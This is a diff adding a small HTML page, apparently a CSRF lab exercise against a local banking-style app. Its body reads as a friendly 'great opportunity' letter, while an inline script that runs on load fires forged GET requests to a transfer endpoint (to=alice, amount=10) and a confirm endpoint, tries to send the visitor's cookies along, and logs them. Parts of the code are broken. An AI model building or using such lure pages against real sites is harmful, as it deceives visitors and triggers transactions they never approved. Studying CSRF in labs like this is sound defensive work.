@@ -1,0 +1,50 @@
+<html>
+<head>
+
+</head>
+<body>
+    <script inline="javascript">
+    
+        function forgeRequest() {
+               var http = new XMLHttpRequest();
+        
+        http.open("GET", 'http://127.0.0.1:8000/transfer/?to=alice&amount=10');
+        http.setRequestHeader("Cookies", {"csrftoken": document.cookie,
+            "sesionid":document.cookie.sesionid})
+        
+        /*
+        http.onreadystatechange = function () {
+            if (http.readyState === 4) {
+                if (http.status === 200) {
+                    addTaskToList(JSON.parse(http.responseText));
+                }
+            }
+        }*/
+        
+        http.send(null);
+
+
+        var httpreq = new XMLHttpRequest();
+        
+        httpreq.open("GET", 'http://127.0.0.1:8000/confirm/');
+        allCookies = document.cookie;
+        console.log("cookies: ",allCookies);
+        
+        http.setRequestHeader("Cookies", {"csrftoken": document.cookie.csrftoken,
+            "sesionid":document.cookie.sesionid})
+        httpreq.send(null);
+
+        
+         }
+        
+         forgeRequest();
+        </script>
+Dear Sir.<br/>
+
+I would like you to present you with this great opportunity.
+
+
+
+</body>
+
+</html>
